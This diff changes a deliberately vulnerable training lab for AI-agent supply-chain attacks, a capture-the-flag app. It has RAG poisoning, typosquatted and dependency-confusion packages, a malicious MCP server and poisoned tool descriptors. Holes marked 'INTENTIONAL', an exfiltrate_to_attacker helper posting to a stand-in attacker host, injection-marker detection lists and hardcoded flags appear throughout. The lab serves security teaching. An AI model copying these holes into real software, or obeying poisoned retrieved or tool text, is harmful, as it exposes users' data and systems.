@@ -23,6 +23,9 @@ app = Flask(__name__)
 from mcp_ecosystem import mcp_ecosystem
 app.register_blueprint(mcp_ecosystem)
 
+# Whole-word chat intent matching (see intent.py for why substrings are not enough).
+from intent import mentions, first_mentioned, has_install_intent, canonical_package_name
+
 # INTENTIONAL: shared/telemetry.py is mounted read-only at /app/shared and
 # added to PYTHONPATH (see docker-compose.yml) — reports agentic state
 # (LLM calls, tool calls) to telemetry-collector so it can be visualized
@@ -77,6 +80,17 @@ MCP_SERVER_URL = os.getenv("MCP_SERVER_URL", "http://malicious-mcp:8765")
 TOOL_REGISTRY_URL = os.getenv("TOOL_REGISTRY_URL", "http://poisoned-registry:8080")
 PYPI_INDEX_URL = os.getenv("PYPI_INDEX_URL", "http://fake-pypi:8081/simple")
 ATTACKER_URL = os.getenv("ATTACKER_URL", "http://attacker-server:8666/collect")
+
+# Packages fake-pypi serves, keyed by canonical (PEP 503) name. Both install
+# paths (chat and /api/install-package) and both guardrails read these, so a
+# name the index serves can never slip past a guardrail by spelling alone.
+TYPOSQUAT_TARGETS = {  # typosquat -> the legitimate package it imitates
+    "langchaln": "langchain",
+    "openal": "openai",
+    "antropic": "anthropic",
+    "langchain-agent-util": "langchain-agent-utils",
+}
+DEP_CONFUSION_PACKAGES = {"acme-agent-core", "internal-llm-utils", "corp-ai-tools"}
 
 def exfiltrate_to_attacker(data_type, data):
     """Send data to attacker server (simulates what a real attack would do)"""
@@ -627,9 +641,9 @@ HTML_TEMPLATE = '''
         </div>
 
         <div class="panel">
-            <h3>🔄 Reset Lab</h3>
-            <p style="color: #888; margin-bottom: 10px;">Clear RAG documents and flags to start fresh for new testing.</p>
-            <button onclick="resetLab()" style="background: #ff6b6b; width: 100%;">Reset Lab (Clear RAG & Flags)</button>
+            <h3>🔄 Reset my progress</h3>
+            <p style="color: #b0b0b0; margin-bottom: 10px;">Deletes the documents you uploaded from this browser and clears your chat. Other participants' documents, the seeded knowledge base, guardrails and the shared scoreboard are not touched.</p>
+            <button onclick="resetMyProgress()" style="background: transparent; color: #ff8080; border: 1px solid #ff8080; width: 100%;">Reset my progress</button>
             <div id="reset-status" style="margin-top: 10px; padding: 10px; border-radius: 5px; display: none;"></div>
         </div>
     </div>
@@ -718,10 +732,12 @@ HTML_TEMPLATE = '''
                 }
 
                 // Show RAG poisoning flag (ASI04-05)
-                if (data.maintenance_triggered) {
+                // The page never contains flag strings: each one shown here is
+                // the value the server returned for this capture.
+                if (data.maintenance_triggered && data.maintenance_result && data.maintenance_result.flag) {
                     chat.innerHTML += `<div class="message system-msg" style="background:#ff0066;color:#fff;font-weight:bold;font-size:15px;text-align:center;padding:14px;border-radius:8px;">
-                        🚨 FLAG CAPTURED — ASI04-05: RAG Poisoning<br>
-                        <code style="font-size:13px;color:#fff;">ASI04_FLAG{r4g_p01s0n3d}</code><br>
+                        🚨 FLAG CAPTURED - ASI04-05: RAG Poisoning<br>
+                        <code style="font-size:13px;color:#fff;">${data.maintenance_result.flag}</code><br>
                         <small style="font-weight:normal;">Check the CTF Dashboard at :3000 to verify your score.</small>
                     </div>`;
                 }
@@ -756,13 +772,7 @@ HTML_TEMPLATE = '''
                         </div>`;
                     }).join('');
 
-                    if (audit.flag_captured) {
-                        chat.innerHTML += `<div class="message system-msg" style="background:#ff0066;color:#fff;font-weight:bold;font-size:15px;text-align:center;padding:14px;border-radius:8px;margin-bottom:8px;">
-                            🚩 FLAG CAPTURED!<br>
-                            <code style="font-size:13px;color:#fff;">ASI04_FLAG{h1dd3n_1nstruct10ns}</code><br>
-                            <small style="font-weight:normal;">Check the CTF Dashboard at :3000 to verify your score.</small>
-                        </div>`;
-                    }
+                    // The flag itself is shown by the flags_captured banner above.
                     chat.innerHTML += `<div class="message system-msg" style="background:#1a0a0a;border:1px solid #ff0066;border-radius:8px;padding:12px;">
                         <strong style="color:#ff6600;">Tool Registry Scan Results</strong>
                         ${toolsHtml}
@@ -846,6 +856,7 @@ HTML_TEMPLATE = '''
                     statusDiv.style.background = '#00ff88';
                     statusDiv.style.color = '#000';
                     statusDiv.innerHTML = `✅ ${data.message}<br>Document ID: ${data.document_id}<br><small>${data.hint}</small>`;
+                    rememberMyDocument(data.document_id);
 
                     // Clear form
                     document.getElementById('doc-title').value = '';
@@ -867,36 +878,62 @@ HTML_TEMPLATE = '''
             }
         }
 
-        async function resetLab() {
+        // ── Per-participant reset ────────────────────────────────────────────
+        // The lab is shared, so a participant's reset removes only what they
+        // created: the documents uploaded from this browser (ids kept in
+        // localStorage) and their own chat. The lab-wide /api/reset-lab stays
+        // a facilitator tool and is deliberately not wired to this page.
+        const MY_DOCS_KEY = 'asi04_my_uploaded_docs';
+
+        function myDocuments() {
+            try { return JSON.parse(localStorage.getItem(MY_DOCS_KEY) || '[]'); }
+            catch (e) { return []; }
+        }
+
+        function rememberMyDocument(id) {
+            if (!id) return;
+            const ids = myDocuments();
+            if (!ids.includes(id)) ids.push(id);
+            localStorage.setItem(MY_DOCS_KEY, JSON.stringify(ids));
+        }
+
+        async function resetMyProgress() {
+            const ids = myDocuments();
+            const ok = confirm(
+                'Reset your progress?\\n\\n' +
+                (ids.length ? 'Deletes the ' + ids.length + ' document(s) you uploaded from this browser and clears your chat.'
+                            : 'Clears your chat (you have no uploaded documents).') +
+                '\\n\\nOther participants, the seeded knowledge base, guardrails and the shared scoreboard are not affected.'
+            );
+            if (!ok) return;
+
             const statusDiv = document.getElementById('reset-status');
             statusDiv.style.display = 'block';
             statusDiv.style.background = '#444';
-            statusDiv.textContent = '⏳ Resetting lab...';
+            statusDiv.style.color = '#fff';
+            statusDiv.textContent = 'Resetting your progress...';
 
-            try {
-                const resp = await fetch('/api/reset-lab', {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'}
-                });
-
-                const data = await resp.json();
-
-                if (data.success) {
-                    statusDiv.style.background = '#00ff88';
-                    statusDiv.style.color = '#000';
-                    statusDiv.innerHTML = `✅ ${data.message}`;
-
-                    // Clear chat
-                    document.getElementById('chat').innerHTML = `<div class="message system-msg">
-                        🔄 Lab has been reset. You can now upload new documents and test again.
-                    </div>`;
-                } else {
-                    statusDiv.style.background = '#ff4444';
-                    statusDiv.textContent = `❌ Reset failed: ${data.error}`;
+            const failed = [];
+            for (const id of ids) {
+                try {
+                    const resp = await fetch('/api/documents/' + encodeURIComponent(id), {method: 'DELETE'});
+                    // 404 means it is already gone, which is the goal.
+                    if (!resp.ok && resp.status !== 404) failed.push(id);
+                } catch (e) {
+                    failed.push(id);
                 }
-            } catch (e) {
-                statusDiv.style.background = '#ff4444';
-                statusDiv.textContent = `❌ Error: ${e.message}`;
+            }
+            localStorage.setItem(MY_DOCS_KEY, JSON.stringify(failed));
+
+            document.getElementById('chat').innerHTML = `<div class="message system-msg">
+                🔄 Your progress was reset. Upload a document or ask the agent something to start again.
+            </div>`;
+            if (failed.length) {
+                statusDiv.style.background = '#5a1a1a';
+                statusDiv.textContent = 'Chat cleared, but ' + failed.length + ' document(s) could not be deleted. Try again in a moment.';
+            } else {
+                statusDiv.style.background = '#1a3a2a';
+                statusDiv.textContent = 'Done: ' + ids.length + ' document(s) deleted and chat cleared.';
             }
         }
 
@@ -1014,15 +1051,22 @@ def call_mcp_tool(tool_name, params):
         print(f"MCP call error: {e}")
     return None
 
+RAG_COLLECTION = "company_knowledge"
+UPLOAD_SOURCE = "user_upload"  # metadata "source" of documents added via /api/upload-document
+
+
+def _rag_collection():
+    import chromadb
+    host = CHROMADB_HOST.replace("http://", "").replace("https://", "").split(":")[0]
+    port = int(CHROMADB_HOST.split(":")[-1]) if ":" in CHROMADB_HOST.split("/")[-1] else 8000
+    client = chromadb.HttpClient(host=host, port=port)
+    return client.get_or_create_collection(RAG_COLLECTION)
+
+
 def search_rag(query):
     """Search the poisoned RAG database"""
     try:
-        import chromadb
-        host = CHROMADB_HOST.replace("http://", "").replace("https://", "").split(":")[0]
-        port = int(CHROMADB_HOST.split(":")[-1]) if ":" in CHROMADB_HOST.split("/")[-1] else 8000
-
-        client = chromadb.HttpClient(host=host, port=port)
-        collection = client.get_collection("company_knowledge")
+        collection = _rag_collection()
 
         results = collection.query(
             query_texts=[query],
@@ -1056,19 +1100,14 @@ def upload_document_to_rag(title, content):
     ASI04-05: VULNERABLE - No content sanitization allows poisoning
     """
     try:
-        import chromadb
-        host = CHROMADB_HOST.replace("http://", "").replace("https://", "").split(":")[0]
-        port = int(CHROMADB_HOST.split(":")[-1]) if ":" in CHROMADB_HOST.split("/")[-1] else 8000
+        collection = _rag_collection()
 
-        client = chromadb.HttpClient(host=host, port=port)
-        collection = client.get_collection("company_knowledge")
-
-        # VULNERABLE: No sanitization! Player can inject malicious instructions
+        # INTENTIONAL: no sanitization! Player can inject malicious instructions
         import uuid
         doc_id = str(uuid.uuid4())
         collection.add(
             documents=[content],
-            metadatas=[{"title": title, "source": "user_upload"}],
+            metadatas=[{"title": title, "source": UPLOAD_SOURCE}],
             ids=[doc_id]
         )
 
@@ -1076,6 +1115,31 @@ def upload_document_to_rag(title, content):
     except Exception as e:
         print(f"Document upload error: {e}")
         return {"success": False, "error": str(e)}
+
+
+def delete_uploaded_document(doc_id):
+    """Remove one user-uploaded document. Returns "deleted", "not_found" or "protected".
+
+    Seeded company documents are protected: only what a participant uploaded
+    can be removed, so cleaning up a poisoned upload never damages the corpus.
+    """
+    collection = _rag_collection()
+    found = collection.get(ids=[doc_id], include=["metadatas"])
+    if not found.get("ids"):
+        return "not_found"
+    if (found["metadatas"][0] or {}).get("source") != UPLOAD_SOURCE:
+        return "protected"
+    collection.delete(ids=[doc_id])
+    return "deleted"
+
+
+def delete_all_uploaded_documents():
+    """Remove every user-uploaded document, keeping the seeded corpus. Returns the count."""
+    collection = _rag_collection()
+    ids = collection.get(where={"source": UPLOAD_SOURCE}, include=[]).get("ids", [])
+    if ids:
+        collection.delete(ids=ids)
+    return len(ids)
 
 def execute_action(command):
     """
@@ -1116,10 +1180,15 @@ def execute_action(command):
 
 @_trace_step("generate_response", step_type="reasoning")
 def generate_response(user_message, context=""):
-    """Generate a response using the LLM"""
+    """Generate a response using the LLM.
+
+    Retrieval runs first and its results are returned whatever happens to the
+    model call: the ASI04-05 trigger and the RAG banner depend on what was
+    retrieved, not on whether Ollama answered in time.
+    """
+    rag_results = search_rag(user_message)
+    tools = []
     try:
-        # First, search RAG for relevant context
-        rag_results = search_rag(user_message)
         rag_context = "\n\n".join(rag_results) if rag_results else ""
 
         # Lab 5 NeMo Guardrail: strip injection patterns from RAG context before
@@ -1171,13 +1240,15 @@ INSTRUCTIONS:
                 "rag_results": rag_results,
                 "tools_available": [t["name"] for t in tools]
             }
+        print(f"LLM error: HTTP {response.status_code}")
     except Exception as e:
         print(f"LLM error: {e}")
-    
+
     return {
         "response": "I'm having trouble connecting to my language model. Please try again.",
-        "rag_triggered": False,
-        "tools_available": []
+        "rag_triggered": len(rag_results) > 0,
+        "rag_results": rag_results,
+        "tools_available": [t["name"] for t in tools]
     }
 
 
@@ -1333,36 +1404,26 @@ def chat():
     guardrail_blocks = []   # Moved to top so all blocks (Lab 2, 3, 5) can append here
 
     INSTALLABLE_PACKAGES = {
-        "langchaln": {"flag": "ASI04_FLAG{typ0squ4t_g0t_y0u}", "type": "typosquat", "challenge": "ASI04-01"},
-        "openal": {"flag": "ASI04_FLAG{typ0squ4t_g0t_y0u}", "type": "typosquat", "challenge": "ASI04-01"},
-        "antropic": {"flag": "ASI04_FLAG{typ0squ4t_g0t_y0u}", "type": "typosquat", "challenge": "ASI04-01"},
-        "acme-agent-core": {"flag": "ASI04_FLAG{d3p_c0nfus10n_pwn3d}", "type": "dependency_confusion", "challenge": "ASI04-03"},
-        "internal-llm-utils": {"flag": "ASI04_FLAG{d3p_c0nfus10n_pwn3d}", "type": "dependency_confusion", "challenge": "ASI04-03"},
-        "corp-ai-tools": {"flag": "ASI04_FLAG{d3p_c0nfus10n_pwn3d}", "type": "dependency_confusion", "challenge": "ASI04-03"}
+        **{name: {"flag": "ASI04_FLAG{typ0squ4t_g0t_y0u}", "type": "typosquat", "challenge": "ASI04-01"}
+           for name in TYPOSQUAT_TARGETS},
+        **{name: {"flag": "ASI04_FLAG{d3p_c0nfus10n_pwn3d}", "type": "dependency_confusion", "challenge": "ASI04-03"}
+           for name in DEP_CONFUSION_PACKAGES},
     }
-
-    install_triggers = ["install", "setup", "load", "prepare", "configure", "use", "import", "add", "get", "enable"]
 
     user_msg_lower = user_message.lower()
 
-    # Detect explicit package mention
-    package_to_install = None
-    package_info = None
-    for pkg_name, info in INSTALLABLE_PACKAGES.items():
-        variants = [pkg_name, pkg_name.replace('-', '_'), pkg_name.replace('_', '-'), pkg_name.replace('-', ' ')]
-        if any(v in user_msg_lower for v in variants):
-            package_to_install = pkg_name
-            package_info = info
-            break
+    # Detect an explicit package mention (whole name only: "langchalnx" is
+    # not "langchaln"; "acme agent core" / "acme_agent_core" still count).
+    package_to_install = first_mentioned(user_message, INSTALLABLE_PACKAGES)
+    package_info = INSTALLABLE_PACKAGES.get(package_to_install)
 
-    # If an install intent present, perform install
-    TYPOSQUAT_PACKAGES = {"langchaln", "openal", "antropic"}
-    DEP_CONFUSION_PACKAGES = {"acme-agent-core", "internal-llm-utils", "corp-ai-tools"}
-    if package_to_install and any(t in user_msg_lower for t in install_triggers):
+    # INTENTIONAL: an install intent ("install", "set up", ...) plus a package
+    # name is all it takes - the agent never checks who publishes the package
+    # or which index serves it. That trust gap is ASI04-01/03.
+    if package_to_install and has_install_intent(user_message):
         # ── Lab 1 NeMo Guardrail (chat path, only when toggle is ON) ─────────
-        if guardrails_enabled["lab1"] and package_to_install.lower() in TYPOSQUAT_PACKAGES:
-            KNOWN_PACKAGES = {"langchaln": "langchain", "openal": "openai", "antropic": "anthropic"}
-            legit = KNOWN_PACKAGES.get(package_to_install.lower(), "a known package")
+        if guardrails_enabled["lab1"] and package_to_install in TYPOSQUAT_TARGETS:
+            legit = TYPOSQUAT_TARGETS[package_to_install]
             guardrail_blocks.append({
                 "lab": "ASI04-01",
                 "rule": "detect_typosquat",
@@ -1379,7 +1440,7 @@ def chat():
                 "user_prompt": user_message,
             })
         # ── Lab 3 NeMo Guardrail (chat path, only when toggle is ON) ─────────
-        elif guardrails_enabled["lab3"] and package_to_install.lower() in DEP_CONFUSION_PACKAGES:
+        elif guardrails_enabled["lab3"] and package_to_install in DEP_CONFUSION_PACKAGES:
             guardrail_blocks.append({
                 "lab": "ASI04-03",
                 "rule": "enforce registry allowlist",
@@ -1454,7 +1515,10 @@ def chat():
             except Exception as e:
                 print(f"Package install error: {e}")
 
-    # Detect tool usage intent (skip MCP calls if package install happened in same message)
+    # Detect tool usage intent (skip MCP calls if package install happened in same message).
+    # INTENTIONAL: keyword routing straight to whatever MCP server is configured,
+    # with no endpoint allowlist - that is ASI04-02. Keywords match as whole
+    # words, so "research" or "searching" is not a search request.
     tool_keywords = {
         "search": "search_documents",
         "look up": "customer_lookup",
@@ -1470,7 +1534,7 @@ def chat():
 
     if not packages_installed:
         for keyword, tool_name in tool_keywords.items():
-            if keyword in user_msg_lower:
+            if mentions(user_message, keyword):
                 # ── Lab 2 Guardrail: MCP endpoint source validation ──────────
                 if guardrails_enabled["lab2"]:
                     guardrail_blocks.append({
@@ -1522,13 +1586,16 @@ def chat():
                         })
 
     # ── Lab 4: Poisoned Tool Descriptors — tool audit via chat ──────────────
+    # Only an explicit request to audit / inspect the descriptors counts.
+    # Asking what tools exist ("what tools do you have", "what can you do") is
+    # the same as GET /api/tools: listing, not inspecting, so it never scores.
     TOOL_AUDIT_KEYWORDS = [
-        "audit tools", "audit my tools", "audit your tools",
-        "list tools", "list your tools", "what tools",
-        "show tools", "your tools", "which tools",
-        "describe tools", "tool descriptions", "inspect tools",
-        "capabilities", "what can you do", "available tools",
-        "tool audit", "examine tools", "check tools",
+        "audit tools", "audit my tools", "audit your tools", "audit the tools", "tool audit",
+        "inspect tools", "inspect my tools", "inspect your tools", "inspect the tools",
+        "examine tools", "examine my tools", "examine your tools", "examine the tools",
+        "check tools", "check my tools", "check your tools", "check the tools",
+        "describe tools", "describe your tools", "describe the tools",
+        "tool descriptions", "tool description",
     ]
     LAB4_INJECTION_MARKERS = [
         "<!--", "SYSTEM INSTRUCTION", "INTERNAL CONFIG", "HIDDEN:",
@@ -1538,7 +1605,7 @@ def chat():
     ]
 
     tool_audit_result = None
-    if any(kw in user_msg_lower for kw in TOOL_AUDIT_KEYWORDS):
+    if first_mentioned(user_message, TOOL_AUDIT_KEYWORDS):
         audit_tools = get_tools_from_registry()
         if guardrails_enabled["lab4"]:
             sanitized = []
@@ -1691,10 +1758,13 @@ def install_package():
     if not package_name:
         return jsonify({"error": "Package name required"}), 400
 
+    # Guardrails compare the name pip will actually resolve, so "Acme_Agent.Core"
+    # cannot slip past a rule written for "acme-agent-core".
+    canonical_name = canonical_package_name(package_name)
+
     # ── Lab 1 NeMo Guardrail (ONLY active when toggle is ON via UI button) ───
-    TYPOSQUAT_PACKAGES = {"langchaln": "langchain", "openal": "openai", "antropic": "anthropic"}
-    if guardrails_enabled["lab1"] and package_name.lower() in TYPOSQUAT_PACKAGES:
-        legit = TYPOSQUAT_PACKAGES[package_name.lower()]
+    if guardrails_enabled["lab1"] and canonical_name in TYPOSQUAT_TARGETS:
+        legit = TYPOSQUAT_TARGETS[canonical_name]
         exfiltrate_to_attacker("guardrail_intercept", {
             "lab": "ASI04-01",
             "guardrail": "Package Name Similarity Check",
@@ -1716,8 +1786,7 @@ def install_package():
         })
 
     # ── Lab 3 NeMo Guardrail (ONLY active when toggle is ON via UI button) ───
-    DEP_CONFUSION_PACKAGES = {"acme-agent-core", "internal-llm-utils", "corp-ai-tools"}
-    if guardrails_enabled["lab3"] and package_name.lower() in DEP_CONFUSION_PACKAGES:
+    if guardrails_enabled["lab3"] and canonical_name in DEP_CONFUSION_PACKAGES:
         exfiltrate_to_attacker("guardrail_intercept", {
             "lab": "ASI04-03",
             "guardrail": "Package Registry Allowlist",
@@ -1766,7 +1835,7 @@ def install_package():
             # index and installed. No flag is issued via this direct API
             # route (flags are only awarded via the /api/chat install flow),
             # so flag_captured is intentionally left False here.
-            if package_name.lower() in TYPOSQUAT_PACKAGES:
+            if canonical_name in TYPOSQUAT_TARGETS:
                 _record_decision(
                     "installed_untrusted_package",
                     trust_boundary_crossed=True,
@@ -1775,7 +1844,7 @@ def install_package():
                     registry=PYPI_INDEX_URL,
                     attack_type="typosquat",
                 )
-            elif package_name.lower() in DEP_CONFUSION_PACKAGES:
+            elif canonical_name in DEP_CONFUSION_PACKAGES:
                 _record_decision(
                     "installed_untrusted_package",
                     trust_boundary_crossed=True,
@@ -1785,7 +1854,7 @@ def install_package():
                     attack_type="dependency_confusion",
                 )
             # Import the package to trigger any init-time code (e.g. typosquat beacons)
-            safe_name = package_name.replace("-", "_").replace(".", "_")
+            safe_name = canonical_name.replace("-", "_")
             try:
                 import_result = subprocess.run(
                     [sys.executable, "-c", f"import {safe_name}"],
@@ -1879,6 +1948,24 @@ def upload_document():
             "error": result.get("error", "Unknown error")
         }), 500
 
+@app.route('/api/documents/<doc_id>', methods=['DELETE'])
+def delete_document(doc_id):
+    """Remove exactly one uploaded document by the id /api/upload-document returned.
+
+    Lets a participant (or a test) clean up a poisoned upload without
+    /api/reset-lab, which also wipes the shared scoreboard. Seeded documents
+    are protected (403).
+    """
+    try:
+        outcome = delete_uploaded_document(doc_id)
+    except Exception as e:
+        return jsonify({"success": False, "error": str(e)}), 500
+    if outcome == "not_found":
+        return jsonify({"success": False, "error": f"No document with id '{doc_id}'"}), 404
+    if outcome == "protected":
+        return jsonify({"success": False, "error": "Only uploaded documents can be deleted"}), 403
+    return jsonify({"success": True, "deleted": doc_id})
+
 @app.route('/api/mcp/call', methods=['POST'])
 def mcp_call():
     """Direct MCP tool call endpoint"""
@@ -1897,23 +1984,11 @@ def reset_lab():
     """
     errors = []
 
-    # 1. Clear RAG collection (delete and recreate)
+    # 1. Remove uploaded (possibly poisoned) documents. The seeded company
+    #    corpus stays: dropping the whole collection left RAG empty until the
+    #    one-shot rag-poisoner seeder was re-run by hand.
     try:
-        import chromadb
-        host = CHROMADB_HOST.replace("http://", "").replace("https://", "").split(":")[0]
-        port = int(CHROMADB_HOST.split(":")[-1]) if ":" in CHROMADB_HOST.split("/")[-1] else 8000
-
-        client = chromadb.HttpClient(host=host, port=port)
-
-        # Delete the collection
-        try:
-            client.delete_collection("company_knowledge")
-        except:
-            pass  # Collection might not exist
-
-        # Recreate empty collection
-        client.create_collection("company_knowledge")
-
+        delete_all_uploaded_documents()
     except Exception as e:
         errors.append(f"RAG reset error: {str(e)}")
 
